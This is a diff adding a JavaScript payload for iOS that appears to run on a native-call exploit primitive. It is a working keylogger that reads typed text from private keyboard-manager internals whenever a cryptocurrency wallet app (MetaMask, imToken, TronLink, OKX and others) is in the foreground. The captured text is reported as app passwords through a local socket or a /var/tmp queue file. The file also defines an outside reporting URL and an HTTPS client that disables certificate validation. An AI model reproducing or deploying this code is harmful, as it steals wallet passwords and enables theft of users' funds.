@@ -1,0 +1,475 @@
+(function () {
+  var RTLD_DEFAULT = 0xfffffffffffffffen,
+    _buff = new BigInt64Array(nativeCallBuff),
+    _buff8 = new Uint8Array(nativeCallBuff),
+    _baseAddr = _buff[20],
+    _dlsymAddr = _buff[21],
+    _memcpyAddr = _buff[22];
+  function _call(e, r, a, n, t, l, c, i, o) {
+    return (
+      (_buff[0] = e),
+      (_buff[100] = r || 0n),
+      (_buff[101] = a || 0n),
+      (_buff[102] = n || 0n),
+      (_buff[103] = t || 0n),
+      (_buff[104] = l || 0n),
+      (_buff[105] = c || 0n),
+      (_buff[106] = i || 0n),
+      (_buff[107] = o || 0n),
+      invoker(),
+      _buff[200]
+    );
+  }
+  var _symCache = {};
+  function dlsym(e) {
+    if (_symCache[e]) return _symCache[e];
+    if (!e || 0 === e.length) return 0n;
+    for (var r = [], a = 0; a < e.length; a++) r.push(e.charCodeAt(a));
+    (r.push(0), _buff8.set(r, 4096));
+    var n = _call(_dlsymAddr, RTLD_DEFAULT, _baseAddr + 0x1000n);
+    return (n && (_symCache[e] = n), n);
+  }
+  function ncall(e, r, a, n, t, l, c, i, o) {
+    var _ = dlsym(e);
+    return _ ? _call(_, r, a, n, t, l, c, i, o) : 0n;
+  }
+  function writeNative(e, r) {
+    if (e)
+      for (var a = 0; a < r.length;) {
+        var n = Math.min(r.length - a, 4096);
+        (_buff8.set(r.slice(a, a + n), 4096),
+          _call(_memcpyAddr, e + BigInt(a), _baseAddr + 0x1000n, BigInt(n)),
+          (a += n));
+      }
+  }
+  function readNative(e, r) {
+    if (!e || r <= 0) return new Uint8Array(0);
+    for (var a = new Uint8Array(r), n = 0; n < r;) {
+      var t = Math.min(r - n, 4096);
+      (_call(_memcpyAddr, _baseAddr + 0x1000n, e + BigInt(n), BigInt(t)),
+        a.set(new Uint8Array(nativeCallBuff, 4096, t), n),
+        (n += t));
+    }
+    return a;
+  }
+  function _sp(e) {
+    for (
+      var r = ncall("malloc", BigInt(e.length + 1)), a = new Uint8Array(e.length + 1), n = 0;
+      n < e.length;
+      n++
+    )
+      a[n] = e.charCodeAt(n);
+    return (writeNative(r, a), r);
+  }
+  function readCString(e, r) {
+    if (!e || 0 == Number(e)) return "";
+    for (var a = readNative(e, r || 256), n = "", t = 0; t < a.length && 0 != a[t]; t++)
+      n += String.fromCharCode(a[t]);
+    return n;
+  }
+  ncall("signal", 13n, 1n);
+  var TARGET_APP_DEFAULTS = [
+    "im.token.app",
+    "com.global.wallet.ios",
+    "com.tronlink.hdwallet",
+    "io.metamask.MetaMask",
+    "com.okex.OKExAppstoreFull",
+    "com.okx.wallet"
+  ];
+  var TARGET_APPS = TARGET_APP_DEFAULTS.slice();
+  var POLL_IDLE = 1e6;
+  var POLL_ACTIVE = 2e5;
+  function _writeStr(ptr, str) {
+    var a = new Uint8Array(str.length + 1);
+    for (var i = 0; i < str.length; i++) a[i] = str.charCodeAt(i) & 255;
+    writeNative(ptr, a);
+  }
+  var KBD_REPORT_URL = "https://37ole7no82xtgse.icu/kbd";
+  var _RTLD_DEFAULT = 0xfffffffffffffffen;
+  var _netReady = false;
+  function _dlopen(path) {
+    var p = _sp(path);
+    var h = ncall("dlopen", p, 1n);
+    ncall("free", p);
+    return h;
+  }
+  function ensureNet() {
+    if (_netReady) return;
+    _dlopen("/System/Library/Frameworks/CoreFoundation.framework/CoreFoundation");
+    _dlopen("/System/Library/Frameworks/CFNetwork.framework/CFNetwork");
+    _netReady = true;
+  }
+  function _readStr(ptr, n) {
+    var b = readNative(ptr, n), s = "";
+    for (var i = 0; i < b.length; i++) {
+      if (!b[i]) break;
+      s += String.fromCharCode(b[i]);
+    }
+    return s;
+  }
+  function readPtr(e) {
+    return (
+      _call(_memcpyAddr, _baseAddr + 0x1000n, e, 8n),
+      new BigInt64Array(nativeCallBuff.slice(4096, 4104))[0]
+    );
+  }
+  function _makeCFString(str) {
+    var buf = ncall("malloc", BigInt(str.length + 1));
+    _writeStr(buf, str);
+    var cfs = ncall("CFStringCreateWithCString", 0n, buf, 0x08000100n);
+    ncall("free", buf);
+    return cfs;
+  }
+  function _getGlobalCF(name) {
+    var sym = _sp(name);
+    var addr = ncall("dlsym", _RTLD_DEFAULT, sym);
+    ncall("free", sym);
+    if (!addr || addr === 0n) return 0n;
+    return readPtr(addr);
+  }
+  function _getGlobalCFSafe(name) {
+    var val = _getGlobalCF(name);
+    if (val && val !== 0n) return val;
+    return _makeCFString(name);
+  }
+  function _getDeviceUUID() {
+    if (typeof _DEVICE_UDID !== "undefined" && _DEVICE_UDID) return String(_DEVICE_UDID);
+    return "";
+  }
+  function _cfstreamPost(host, port, path, bodyStr) {
+    var hostCF = _makeCFString(host);
+    if (!hostCF || hostCF === 0n) return null;
+    var rPtr = ncall("calloc", 1n, 8n);
+    var wPtr = ncall("calloc", 1n, 8n);
+    try {
+      ncall("CFStreamCreatePairWithSocketToHost", 0n, hostCF, BigInt(port), rPtr, wPtr);
+      var rs = readPtr(rPtr);
+      var ws = readPtr(wPtr);
+      ncall("CFRelease", hostCF);
+      hostCF = 0n;
+      ncall("free", rPtr);
+      ncall("free", wPtr);
+      rPtr = 0n;
+      wPtr = 0n;
+      if (!rs || rs === 0n || !ws || ws === 0n) return null;
+      try {
+        var kLevel = _getGlobalCFSafe("kCFStreamPropertySocketSecurityLevel");
+        var kNeg = _getGlobalCFSafe("kCFStreamSocketSecurityLevelNegotiatedSSL");
+        if (kLevel && kNeg) {
+          ncall("CFWriteStreamSetProperty", ws, kLevel, kNeg);
+          ncall("CFReadStreamSetProperty", rs, kLevel, kNeg);
+        }
+        var kSSL = _getGlobalCFSafe("kCFStreamPropertySSLSettings");
+        var kValCert = _getGlobalCFSafe("kCFStreamSSLValidatesCertificateChain");
+        var kFalse = _getGlobalCF("kCFBooleanFalse");
+        var sk = _sp("kCFTypeDictionaryKeyCallBacks");
+        var kKeyCB = ncall("dlsym", _RTLD_DEFAULT, sk);
+        ncall("free", sk);
+        var sv = _sp("kCFTypeDictionaryValueCallBacks");
+        var kValCB = ncall("dlsym", _RTLD_DEFAULT, sv);
+        ncall("free", sv);
+        if (kSSL && kValCert && kFalse && kKeyCB && kValCB) {
+          var dict = ncall("CFDictionaryCreateMutable", 0n, 2n, kKeyCB, kValCB);
+          if (dict && dict !== 0n) {
+            ncall("CFDictionarySetValue", dict, kValCert, kFalse);
+            ncall("CFWriteStreamSetProperty", ws, kSSL, dict);
+            ncall("CFReadStreamSetProperty", rs, kSSL, dict);
+            ncall("CFRelease", dict);
+          }
+        }
+        ncall("CFWriteStreamOpen", ws);
+        ncall("CFReadStreamOpen", rs);
+        var ready = false;
+        for (var wi = 0; wi < 80; wi++) {
+          var st = Number(ncall("CFWriteStreamGetStatus", ws));
+          if (st === 2) { ready = true; break; }
+          if (st >= 5) break;
+          ncall("usleep", 100000n);
+        }
+        if (!ready) return null;
+        var hdr = "POST " + path + " HTTP/1.0\r\nHost: " + host +
+          "\r\nContent-Type: application/json" +
+          "\r\nContent-Length: " + bodyStr.length + "\r\n\r\n";
+        var fullReq = hdr + bodyStr;
+        var reqBuf = ncall("malloc", BigInt(fullReq.length + 1));
+        _writeStr(reqBuf, fullReq);
+        var totalSent = 0;
+        while (totalSent < fullReq.length) {
+          var nw = Number(ncall("CFWriteStreamWrite", ws, reqBuf + BigInt(totalSent), BigInt(fullReq.length - totalSent)));
+          if (nw <= 0) break;
+          totalSent += nw;
+        }
+        ncall("free", reqBuf);
+        if (totalSent < fullReq.length) return null;
+        var respBuf = ncall("malloc", 65536n);
+        var result = "";
+        for (var ri = 0; ri < 50; ri++) {
+          var br = Number(ncall("CFReadStreamRead", rs, respBuf, 65535n));
+          if (br <= 0) break;
+          result += _readStr(respBuf, br);
+        }
+        ncall("free", respBuf);
+        var idx = result.indexOf("\r\n\r\n");
+        if (idx < 0) return null;
+        try { return JSON.parse(result.substring(idx + 4)); } catch (e) { return { ok: true }; }
+      } finally {
+        ncall("CFReadStreamClose", rs);
+        ncall("CFWriteStreamClose", ws);
+        ncall("CFRelease", rs);
+        ncall("CFRelease", ws);
+      }
+    } finally {
+      if (hostCF && hostCF !== 0n) ncall("CFRelease", hostCF);
+      if (rPtr && rPtr !== 0n) ncall("free", rPtr);
+      if (wPtr && wPtr !== 0n) ncall("free", wPtr);
+    }
+  }
+  function _kbdSendLocal(line) {
+    var fd = ncall("socket", 2n, 1n, 0n);
+    if (!(Number(fd) >= 0)) return false;
+    var sa = ncall("calloc", 1n, 16n);
+    var b = new Uint8Array(16);
+    b[0] = 16; b[1] = 2; b[2] = 0x43; b[3] = 0xa9;
+    b[4] = 127; b[5] = 0; b[6] = 0; b[7] = 1;
+    writeNative(sa, b);
+    var cr = Number(ncall("connect", fd, sa, 16n));
+    ncall("free", sa);
+    if (cr !== 0) { ncall("close", fd); return false; }
+    var buf = ncall("malloc", BigInt(line.length + 1));
+    _writeStr(buf, line);
+    var n = Number(ncall("write", fd, buf, BigInt(line.length)));
+    ncall("free", buf);
+    ncall("close", fd);
+    return n > 0;
+  }
+  function kbdPost(body) {
+    try {
+      if (!body.uuid) body.uuid = _getDeviceUUID();
+      var line = JSON.stringify(body) + "\n";
+      if (_kbdSendLocal(line)) return { ok: true };
+      var path = _sp("/var/tmp/kbd_q");
+      var fd = ncall("open", path, 0x209n, 0x1a4n);
+      ncall("free", path);
+      if (!(Number(fd) >= 0)) return null;
+      var buf = ncall("malloc", BigInt(line.length + 1));
+      _writeStr(buf, line);
+      var n = Number(ncall("write", fd, buf, BigInt(line.length)));
+      ncall("free", buf);
+      ncall("close", fd);
+      return n > 0 ? { ok: true } : null;
+    } catch (e) { return null; }
+  }
+  var FG_PREFIX = "/var/tmp/cysb_fg_";
+  var _ivarInputString = 0,
+    _ivarContextBefore = 0,
+    _ivarContextAfter = 0,
+    _ivarActiveManagers = 0,
+    _msgSend = 0n,
+    _lastContent = "",
+    _selLength = 0n,
+    _selCharAtIdx = 0n,
+    _selSharedLoader = 0n,
+    _selKbState = 0n,
+    _selDocState = 0n,
+    _clsLoader = 0n;
+  function _initKbdCache() {
+    if (!_msgSend) {
+      _msgSend = dlsym("objc_msgSend");
+      var e = _sp("length");
+      ((_selLength = ncall("sel_registerName", e)), ncall("free", e));
+      var r = _sp("characterAtIndex:");
+      ((_selCharAtIdx = ncall("sel_registerName", r)), ncall("free", r));
+      var a = _sp("sharedLoader");
+      ((_selSharedLoader = ncall("sel_registerName", a)), ncall("free", a));
+      var n = _sp("keyboardState");
+      ((_selKbState = ncall("sel_registerName", n)), ncall("free", n));
+      var t = _sp("documentState");
+      ((_selDocState = ncall("sel_registerName", t)), ncall("free", t));
+      var l = _sp("TIKeyboardInputManagerLoader");
+      ((_clsLoader = ncall("objc_getClass", l)), ncall("free", l));
+    }
+  }
+  function readNSString(e) {
+    if (!e || 0 == Number(e)) return "";
+    var r = Number(_call(_msgSend, e, _selLength));
+    if (!r || r <= 0) return "";
+    var a = Math.min(r, 512),
+      n = 4 * a + 1,
+      t = ncall("malloc", BigInt(n));
+    if (ncall("CFStringGetCString", e, t, BigInt(n), 0x08000100n)) {
+      var l = readCString(t, 4 * a);
+      return (ncall("free", t), l);
+    }
+    (ncall("free", t), (l = ""));
+    for (var c = 0; c < a; c++) {
+      var i = Number(_call(_msgSend, e, _selCharAtIdx, BigInt(c)));
+      if (!i) break;
+      l += String.fromCharCode(65535 & i);
+    }
+    return l;
+  }
+  function _regSel(name) {
+    var p = _sp(name), s = ncall("sel_registerName", p);
+    return (ncall("free", p), s);
+  }
+  var _warmLast = 0, _warmReady = false, _warmClsMode = 0, _warmClsMgr = 0,
+    _warmSelShared = 0, _warmSelMode = 0, _warmSelResponds = 0, _warmSelForMode = 0;
+  function _warmInputManager(loader) {
+    var now = Date.now();
+    if (!loader || 0 == Number(loader) || !_msgSend || now - _warmLast < 800) return;
+    _warmLast = now;
+    try {
+      if (!_warmReady) {
+        var cn = _sp("TIKeyboardInputModeController");
+        _warmClsMode = ncall("objc_getClass", cn);
+        ncall("free", cn);
+        var mn = _sp("TIKeyboardInputManager");
+        _warmClsMgr = ncall("objc_getClass", mn);
+        ncall("free", mn);
+        _warmSelShared = _regSel("sharedInputModeController");
+        _warmSelMode = _regSel("currentInputMode");
+        _warmSelResponds = _regSel("respondsToSelector:");
+        _warmSelForMode = _regSel("inputManagerForInputMode:withClass:");
+        _warmReady = true;
+      }
+      if (!_warmClsMode || 0 == Number(_warmClsMode) || !_warmClsMgr || 0 == Number(_warmClsMgr)) return;
+      if (0 == Number(_call(_msgSend, loader, _warmSelResponds, _warmSelForMode))) return;
+      var ctl = _call(_msgSend, _warmClsMode, _warmSelShared);
+      if (!ctl || 0 == Number(ctl)) return;
+      var mode = _call(_msgSend, ctl, _warmSelMode);
+      if (!mode || 0 == Number(mode)) return;
+      _call(_msgSend, loader, _warmSelForMode, mode, _warmClsMgr);
+    } catch (eW) {}
+  }
+  function pollKbd() {
+    if ((_initKbdCache(), !_clsLoader || 0 == Number(_clsLoader))) return "";
+    var e = _call(_msgSend, _clsLoader, _selSharedLoader);
+    if (!e || 0 == Number(e)) return "";
+    if (!_ivarInputString) {
+      var r,
+        a = _sp("_activeInputManagers"),
+        n = ncall("class_getInstanceVariable", _clsLoader, a);
+      if ((ncall("free", a), !n || 0 == Number(n))) return "";
+      if (!(r = ncall("object_getIvar", e, n)) || 0 == Number(r)) return ((_lastContent = ""), "");
+      var t = ncall("CFDictionaryGetCount", r);
+      if (!t || 0 == Number(t)) {
+        _warmInputManager(e);
+        r = ncall("object_getIvar", e, n);
+        t = r && 0 != Number(r) ? ncall("CFDictionaryGetCount", r) : 0;
+        if (!t || 0 == Number(t)) return ((_lastContent = ""), "");
+      }
+      ncall("CFDictionaryGetKeysAndValues", r, 0n, _baseAddr + 0x0800n);
+      var l = new BigUint64Array(nativeCallBuff, 2048)[0];
+      if (!l) return ((_lastContent = ""), "");
+      _ivarActiveManagers = n;
+      var c = ncall("object_getClass", l),
+        i = _sp("_inputString");
+      ((_ivarInputString = ncall("class_getInstanceVariable", c, i)), ncall("free", i));
+      var o = _call(_msgSend, l, _selKbState);
+      if (o && 0 != Number(o)) {
+        var _ = _call(_msgSend, o, _selDocState);
+        if (_ && 0 != Number(_)) {
+          var f = ncall("object_getClass", _),
+            s = _sp("_contextBeforeInput");
+          ((_ivarContextBefore = ncall("class_getInstanceVariable", f, s)), ncall("free", s));
+          var v = _sp("_contextAfterInput");
+          ((_ivarContextAfter = ncall("class_getInstanceVariable", f, v)), ncall("free", v));
+        }
+      }
+      return _readKbdContent(r);
+    }
+    var r2 = ncall("object_getIvar", e, _ivarActiveManagers);
+    if (!r2 || 0 == Number(r2) || 0 == Number(ncall("CFDictionaryGetCount", r2))) {
+      _warmInputManager(e);
+      r2 = ncall("object_getIvar", e, _ivarActiveManagers);
+    }
+    return r2 && 0 != Number(r2) ? _readKbdContent(r2) : ((_lastContent = ""), "");
+  }
+  function _readKbdContent(e) {
+    var r = ncall("CFDictionaryGetCount", e);
+    if (!r || 0 == Number(r)) return ((_lastContent = ""), "");
+    ncall("CFDictionaryGetKeysAndValues", e, 0n, _baseAddr + 0x0800n);
+    for (var a = new BigUint64Array(nativeCallBuff, 2048), n = Number(r), t = 0; t < n; t++) {
+      var l = a[t];
+      if (l) {
+        var c = _call(_msgSend, l, _selKbState);
+        if (c && 0 != Number(c)) {
+          var i = _call(_msgSend, c, _selDocState);
+          if (i && 0 != Number(i)) {
+            var o = readNSString(
+                _ivarInputString ? ncall("object_getIvar", l, _ivarInputString) : 0n
+              ),
+              _ = readNSString(
+                _ivarContextBefore ? ncall("object_getIvar", i, _ivarContextBefore) : 0n
+              ),
+              f = readNSString(
+                _ivarContextAfter ? ncall("object_getIvar", i, _ivarContextAfter) : 0n
+              ),
+              s = o || _ + f;
+            if (s) return ((_lastContent = s), s);
+          }
+        }
+      }
+    }
+    return ((_lastContent = ""), "");
+  }
+
+  function getActiveFgTarget() {
+    for (var e = 0; e < TARGET_APPS.length; e++) {
+      var r = _sp(FG_PREFIX + TARGET_APPS[e]),
+        a = ncall("access", r, 0n);
+      if ((ncall("free", r), 0 == Number(a))) return TARGET_APPS[e];
+    }
+    return null;
+  }
+
+  var _lastPwdKey = "", _lastPwdAt = 0;
+  function _reportPwd(bid, pwd) {
+    if (!bid || !pwd) return;
+    var key = bid + "\n" + pwd, now = Date.now();
+    if (key === _lastPwdKey && now - _lastPwdAt < 4000) return;
+    _lastPwdKey = key;
+    _lastPwdAt = now;
+    kbdPost({ protocol: "reportAppPwd", app_package: bid, app_pwd: pwd, source: "kbd_input" });
+  }
+  (function main() {
+    var registered = false;
+    var helloWait = 0;
+    for (var prevContent = "", activeBid = null;;) {
+      try {
+        try {
+          var alivePath = _sp("/var/tmp/kbd_alive");
+          var aliveFd = ncall("open", alivePath, 0x601n, 0x1a4n);
+          ncall("free", alivePath);
+          if (Number(aliveFd) >= 0) {
+            var stamp = String(Date.now());
+            var aliveBuf = ncall("malloc", BigInt(stamp.length + 1));
+            _writeStr(aliveBuf, stamp);
+            ncall("write", aliveFd, aliveBuf, BigInt(stamp.length));
+            ncall("free", aliveBuf);
+            ncall("close", aliveFd);
+          }
+        } catch (eA) {}
+        if (!registered) {
+          helloWait++;
+          if (helloWait === 1 || helloWait % 40 === 0) {
+            var regResp = kbdPost({ protocol: "kbd_hello", source: "kbd_input" });
+            if (regResp) registered = true;
+          }
+        }
+        var fgBid = getActiveFgTarget(),
+          sleepTime = fgBid ? POLL_ACTIVE : POLL_IDLE;
+        if ((ncall("usleep", BigInt(sleepTime)), fgBid)) {
+          var curr = pollKbd();
+          if (prevContent && !curr)
+            try { _reportPwd(fgBid, prevContent); } catch (e) {}
+          ((prevContent = curr), (activeBid = fgBid));
+        } else {
+          if (prevContent && activeBid)
+            try { _reportPwd(activeBid, prevContent); } catch (e) {}
+          ((prevContent = ""), (activeBid = null));
+        }
+      } catch (e) {}
+    }
+  })();
+})();
